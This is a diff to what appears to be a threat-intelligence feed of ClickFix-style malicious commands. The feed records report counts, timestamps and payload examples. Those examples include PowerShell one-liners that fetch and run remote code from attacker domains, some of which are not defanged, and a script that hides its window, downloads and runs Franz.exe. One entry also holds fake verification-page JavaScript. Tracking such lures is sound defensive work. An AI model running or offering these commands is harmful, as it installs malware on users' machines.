@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 84,
-    "ReportCount": 84,
+    "DistinctPayloadCount": 89,
+    "ReportCount": 89,
     "FirstSeen": "2026-11-24T12:50:28.989000+00:00",
-    "LastSeen": "2026-11-30T20:29:38.002000+00:00",
+    "LastSeen": "2026-11-30T22:30:56.975000+00:00",
     "ReportIds": [
       "cmwup06pq00gq0nmlesdeyr9i",
       "cmwuwyzjh05wa0nmlhr2fderx",
@@ -89,7 +89,12 @@
       "cmx3ca3w70wiq0oml07heua5h",
       "cmx3d1gl70xbt0omlfwdshzsq",
       "cmx3pcats04hi0omlx7tbjnew",
-      "cmx3q1rme05jl0omlnnou2r7d"
+      "cmx3q1rme05jl0omlnnou2r7d",
+      "cmx3sszxp09340oml0ahq9seq",
+      "cmx3te5kh09x80omlzlfr9nll",
+      "cmx3tf7me09ye0omlkyo39u5j",
+      "cmx3tg00f0a240omlrgkltzr0",
+      "cmx3uds3p0b4d0omlyjaotou6"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -115,15 +120,18 @@
       "irm 'codes-veri.beer/2ef050ab49bc0369'|iex;",
       "irm 'codes-veri.beer/316ff8fb219ed847'|iex;",
       "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
+      "irm 'codes-veri.beer/3bd60c4a84852055'|iex;",
       "irm 'codes-veri.beer/3f18fab7334aff64'|iex;",
       "irm 'codes-veri.beer/41c8409a65e6460e'|iex;",
       "irm 'codes-veri.beer/430b6c6862caa0db'|iex;",
       "irm 'codes-veri.beer/45553376c9681e4e'|iex;",
       "irm 'codes-veri.beer/45dd8a348b91d99e'|iex;",
+      "irm 'codes-veri.beer/500d2e12da76491b'|iex;",
       "irm 'codes-veri.beer/5edcb973dd948528'|iex;",
       "irm 'codes-veri.beer/600933c30d8fc133'|iex;",
       "irm 'codes-veri.beer/600c7da1bae18441'|iex;",
       "irm 'codes-veri.beer/678092fa0b4b0548'|iex;",
+      "irm 'codes-veri.beer/768a7c61cb7b74f4'|iex;",
       "irm 'codes-veri.beer/7df373e3e15b5f53'|iex;",
       "irm 'codes-veri.beer/822a971cf0a2b955'|iex;",
       "irm 'codes-veri.beer/82b974e31e5f312f'|iex;",
@@ -131,6 +139,7 @@
       "irm 'codes-veri.beer/86f660a3b7d0fcb9'|iex;",
       "irm 'codes-veri.beer/8a9b3e727c9a4d36'|iex;",
       "irm 'codes-veri.beer/906e6be9cab1f0c0'|iex;",
+      "irm 'codes-veri.beer/9121999456729ee7'|iex;",
       "irm 'codes-veri.beer/94bc8b5c60e1af81'|iex;",
       "irm 'codes-veri.beer/98006ed3e2365a34'|iex;",
       "irm 'codes-veri.beer/9e9b33ba9d5e4e91'|iex;",
@@ -155,6 +164,7 @@
       "irm 'codes-veri.beer/e908ef8a2e398ad4'|iex;",
       "irm 'codes-veri.beer/ebef772dcd64b5e4'|iex;",
       "irm 'codes-veri.beer/f072edaaf0267d85'|iex;",
+      "irm 'codes-veri.beer/f2ef786ca5f4c4e6'|iex;",
       "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
       "irm 'codes-veri.beer/ff9fd1f2d506d298'|iex;",
       "irm 'img-codes-cloude[.]info/0c422f1bf6150bfd'|iex;",
@@ -552,6 +562,21 @@
     ]
   },
   {
+    "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"; exit",
+    "DistinctPayloadCount": 2,
+    "ReportCount": 2,
+    "FirstSeen": "2026-11-30T20:42:29.221000+00:00",
+    "LastSeen": "2026-11-30T21:34:25.451000+00:00",
+    "ReportIds": [
+      "cmx3qiaoi05z70omlxoganb61",
+      "cmx3sd38408i00omlaoyiu1k4"
+    ],
+    "PayloadExamples": [
+      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d5fbf25b19abdb5e -useb).Content))\"; exit",
+      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d8709d495fb1719a -useb).Content))\"; exit"
+    ]
+  },
+  {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
     "ReportCount": 48,
@@ -841,19 +866,6 @@
     ],
     "PayloadExamples": [
       "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/5b21dc7df8466047 -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e"
-    ]
-  },
-  {
-    "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"; exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-30T20:42:29.221000+00:00",
-    "LastSeen": "2026-11-30T20:42:29.221000+00:00",
-    "ReportIds": [
-      "cmx3qiaoi05z70omlxoganb61"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d5fbf25b19abdb5e -useb).Content))\"; exit"
     ]
   },
   {
